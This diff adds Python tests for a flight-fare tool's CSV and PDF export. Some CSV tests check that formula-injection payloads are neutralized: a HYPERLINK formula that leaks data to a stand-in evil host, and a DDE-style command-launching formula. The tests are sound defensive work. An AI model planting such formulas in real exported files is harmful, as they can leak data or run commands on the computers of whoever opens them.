@@ -440,3 +440,125 @@ class TestRenderPdf:
         out = render_pdf(result)
         assert isinstance(out, bytes)
         assert out[:4] == b"%PDF"
+
+
+# ---------------------------------------------------------------------------
+# CSV formula-injection neutralization (codereview fix, CWE-1236)
+# ---------------------------------------------------------------------------
+
+class TestCsvFormulaInjection:
+    def _one_cell_result(self, city, cell_overrides=None):
+        cell = {
+            "dep": "2026-12-12", "ret": "2027-01-04",
+            "cheapest_cad": 100, "stops": 1, "duration_min": 875,
+            "nonstop_cad": None, "chosen": "cheapest", "chosen_cad": 100,
+            "chosen_stops": 1, "chosen_duration_min": 875,
+            "airlines": ["Air Canada"], "layovers": [],
+            "source": "test", "book": "https://example.com/book",
+        }
+        cell.update(cell_overrides or {})
+        return {"results": [{"city": city, "iata": "PVG", "grid": [[cell]]}]}
+
+    def _rows(self, result):
+        import csv as _csv
+        import io as _io
+        from export import render_csv
+        return list(_csv.reader(_io.StringIO(render_csv(result))))
+
+    def test_city_formula_neutralized(self):
+        """A client-controlled city like =HYPERLINK(...) must not open as an
+        executing formula in Excel/Sheets — it gets the standard ' prefix."""
+        payload = '=HYPERLINK("http://evil.example/?leak","open")'
+        rows = self._rows(self._one_cell_result(payload))
+        assert rows[1][0] == "'" + payload
+
+    def test_all_trigger_chars_neutralized(self):
+        for ch in ("=", "+", "-", "@", "\t"):
+            payload = ch + "cmd"
+            rows = self._rows(self._one_cell_result(payload))
+            assert rows[1][0] == "'" + payload, repr(ch)
+
+    def test_provider_fields_neutralized(self):
+        """airlines/book/source come from provider responses — same sink."""
+        rows = self._rows(self._one_cell_result("Shanghai", {
+            "airlines": ["=2+5|' /C calc'!A0"],
+            "book": "@evil",
+        }))
+        header = rows[0]
+        row = rows[1]
+        assert row[header.index("airlines")].startswith("'=")
+        assert row[header.index("book")] == "'@evil"
+
+    def test_normal_fields_unchanged(self):
+        rows = self._rows(self._one_cell_result("Shanghai"))
+        row = rows[1]
+        assert row[0] == "Shanghai"
+        assert row[1] == "PVG"
+        assert row[2] == "2026-12-12"
+        assert row[4] == "100"
+        assert row[16] == "https://example.com/book"
+
+
+# ---------------------------------------------------------------------------
+# PDF fixes: zero-price best line + jagged-grid clamping (codereview fixes)
+# ---------------------------------------------------------------------------
+
+class TestPdfEdgeCases:
+    @staticmethod
+    def _pdf_text(out):
+        import re
+        import zlib
+        blob = b""
+        for m in re.finditer(rb"stream\r?\n(.*?)\r?\nendstream", out, re.S):
+            try:
+                blob += zlib.decompress(m.group(1))
+            except Exception:
+                pass
+        return blob
+
+    def test_zero_price_best_renders_as_fare_not_no_options(self):
+        """chosen_cad == 0 is a real (if odd) price: the summary must render it,
+        not claim 'no priceable options' (the old truthiness bug)."""
+        from export import render_pdf
+        result = {
+            "origin": "YYZ", "adults": 2, "child_ages": [], "families": 1,
+            "results": [{
+                "city": "Shanghai", "iata": "PVG",
+                "best": {"dep": "2026-12-12", "ret": "2027-01-04",
+                         "chosen_cad": 0, "chosen": "cheapest",
+                         "chosen_stops": 0},
+                "grid": [],
+            }],
+        }
+        blob = self._pdf_text(render_pdf(result))
+        assert b"no priceable options" not in blob
+        assert b"Best: CA$0" in blob
+
+    def test_jagged_grid_rows_clamped_to_header_width(self):
+        """A row longer than grid[0] must not draw past the header's columns
+        (the header width comes from grid[0] only); shorter rows are padded."""
+        from export import render_pdf
+
+        def cell(dep, ret, price):
+            return {"dep": dep, "ret": ret, "cheapest_cad": price,
+                    "chosen": "cheapest", "chosen_cad": price, "chosen_stops": 0,
+                    "source": "t"}
+
+        result = {
+            "origin": "YYZ", "adults": 2, "child_ages": [], "families": 1,
+            "results": [{
+                "city": "Shanghai", "iata": "PVG", "best": None,
+                "grid": [
+                    [cell("2026-12-12", "2027-01-04", 100)],
+                    # longer than grid[0]: the 77777 overflow cell must be clamped
+                    [cell("2026-12-13", "2027-01-04", 200),
+                     cell("2026-12-13", "2027-01-05", 77777)],
+                    [],  # shorter row: padded, must not crash
+                ],
+            }],
+        }
+        out = render_pdf(result)
+        assert out[:4] == b"%PDF"
+        blob = self._pdf_text(out)
+        assert b"CA$200" in blob       # in-bounds cell rendered
+        assert b"77,777" not in blob   # overflow cell clamped away
